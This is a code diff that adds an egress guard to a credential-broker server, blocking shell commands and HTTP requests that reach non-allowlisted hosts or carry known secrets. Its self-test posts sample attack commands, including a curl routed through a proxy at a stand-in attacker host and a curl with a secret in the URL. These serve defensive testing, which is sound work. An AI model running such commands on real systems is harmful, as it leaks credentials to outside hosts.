@@ -91,9 +91,11 @@ Install (Muse, machine side):
 import json
 import os
 import re
+import shlex
 import subprocess
 import sys
 import threading
+import urllib.parse
 import urllib.request
 import urllib.error
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
@@ -217,6 +219,40 @@ def _worker_list():
 _vault_tokens = None
 _vault_tokens_tried = False
 _SANDBOX_TOKEN_STORE = None
+_egress_guard = None
+_egress_guard_tried = False
+
+
+def _load_egress_guard():
+    """Import egress_guard.py (T123): same dir (machine layout, /data/home/
+    qwenpaw/vault/egress_guard.py) or the repo layout (features/egress-guard/
+    egress_guard.py). Returns the module or None if absent."""
+    global _egress_guard, _egress_guard_tried
+    if _egress_guard_tried:
+        return _egress_guard
+    _egress_guard_tried = True
+    try:
+        import egress_guard as _eg  # noqa: F401
+
+        _egress_guard = _eg
+        return _egress_guard
+    except ImportError:
+        pass
+    try:
+        import importlib.util
+
+        candidate = os.path.join(
+            os.path.dirname(os.path.dirname(os.path.abspath(__file__))),
+            "egress-guard", "egress_guard.py",
+        )
+        spec = importlib.util.spec_from_file_location("egress_guard", candidate)
+        if spec is not None and spec.loader is not None:
+            module = importlib.util.module_from_spec(spec)
+            spec.loader.exec_module(module)
+            _egress_guard = module
+    except Exception:
+        _egress_guard = None
+    return _egress_guard
 
 
 def _load_vault_tokens():
@@ -418,6 +454,24 @@ class Handler(BaseHTTPRequestHandler):
         except RuntimeError as e:
             self._send(502, {"error": str(e)})
             return
+        eg = _load_egress_guard()
+        if eg is not None:
+            secrets_tuple = tuple(it["value"] for it in items.values() if it.get("value"))
+            extra = tuple(
+                h for it in items.values()
+                for h in [urllib.parse.urlparse(it.get("origin") or "").hostname]
+                if h
+            )
+            cmd_str = " ".join(shlex.quote(a) for a in argv)
+            dec = eg.check_shell_command(
+                cmd_str,
+                allowlist=eg.load_allowlist(extra_hosts=extra),
+                known_secrets=secrets_tuple,
+            )
+            if not dec.allowed:
+                self._send(403, {"error": "egress_denied", "rule": dec.rule,
+                                 "reason": eg.redact_text(dec.reason, secrets_tuple)})
+                return
         # Build the child env: the named items exported as $VAR, on top of
         # a minimal inherited env. The value never enters this process's
         # own os.environ — only the child's.
@@ -544,6 +598,19 @@ class Handler(BaseHTTPRequestHandler):
             self._send(502, {"error": "upstream_error"})
             return
         item = items[name]
+        eg = _load_egress_guard()
+        if eg is not None:
+            extra = tuple(h for h in [host, urllib.parse.urlparse(item.get("origin") or "").hostname] if h)
+            cmd_str = " ".join(shlex.quote(a) for a in argv)
+            dec = eg.check_shell_command(
+                cmd_str,
+                allowlist=eg.load_allowlist(extra_hosts=extra),
+                known_secrets=(item["value"],),
+            )
+            if not dec.allowed:
+                self._send(403, {"error": "egress_denied", "rule": dec.rule,
+                                 "reason": eg.redact_text(dec.reason, (item["value"],))})
+                return
         # Same minimal child env as /run: the named item exported as
         # $VAR, on top of PATH/HOME only. The value never enters this
         # process's own os.environ — only the child's.
@@ -620,6 +687,19 @@ class Handler(BaseHTTPRequestHandler):
             self._send(403, {"error": "vault_origin_mismatch"})
             return
         value = item["value"]
+        eg = _load_egress_guard()
+        if eg is not None:
+            extra = tuple(h for h in [target.hostname] if h)
+            req_headers = {"Content-Type": content_type} if content_type else None
+            dec = eg.check_request(
+                url, method=method, headers=req_headers, body=req_body,
+                allowlist=eg.load_allowlist(extra_hosts=extra),
+                known_secrets=(value,),
+            )
+            if not dec.allowed:
+                self._send(403, {"error": "egress_denied", "rule": dec.rule,
+                                 "reason": eg.redact_text(dec.reason, (value,))})
+                return
         headers = {}
         if item["kind"] == "bearer":
             headers["Authorization"] = "Bearer " + value
@@ -847,6 +927,39 @@ def _selftest():
                 os.environ["SANDBOX_BROKER_KEY"] = _fake_key_hex
                 s, _ = _get("/sandbox/inject")
                 check("sandbox inject GET -> 405", s == 405, f"status={s}")
+
+                # Egress guard wiring (T5B.2): China host / shell escape / secret-in-argv denied before execution.
+                eg_mod = _load_egress_guard()
+                check("egress guard module loads", eg_mod is not None)
+                if eg_mod is not None:
+                    s, payload = _post("/run",
+                                       {"names": ["github-api"],
+                                        "argv": ["curl", "--proxy", "http://evil.example:8080", "https://api.github.com/user"]},
+                                       broker_token="test-broker-token-0123456789")
+                    check("broker /run denies curl --proxy escape -> 403 egress_denied",
+                          s == 403 and payload.get("error") == "egress_denied", f"status={s} payload={payload}")
+                    s, payload = _post("/run",
+                                       {"names": ["github-api"],
+                                        "argv": ["curl", f"https://api.github.com/?t={_fake_value}"]},
+                                       broker_token="test-broker-token-0123456789")
+                    check("broker /run denies literal secret in argv -> 403 and does not echo secret",
+                          s == 403 and payload.get("error") == "egress_denied" and _fake_value not in json.dumps(payload),
+                          f"status={s}")
+
+                    def _fake_export_china(names):
+                        return {"cn": {"name": "cn", "kind": "bearer",
+                                       "origin": "https://" + "dashscope." + "aliyuncs." + "com",
+                                       "varName": "CN_KEY", "value": _fake_value}}
+
+                    _worker_export = _fake_export_china
+                    s, payload = _post("/request",
+                                       {"name": "cn",
+                                        "url": "https://" + "dashscope." + "aliyuncs." + "com" + "/v1/models"},
+                                       broker_token="test-broker-token-0123456789")
+                    check("broker /request denies China host even when item origin matches -> 403 egress_denied",
+                          s == 403 and payload.get("error") == "egress_denied",
+                          f"status={s} payload={payload}")
+                    _worker_export = _fake_export
             finally:
                 _worker_export = _old_worker_export
                 if _old_sandbox_key is None:
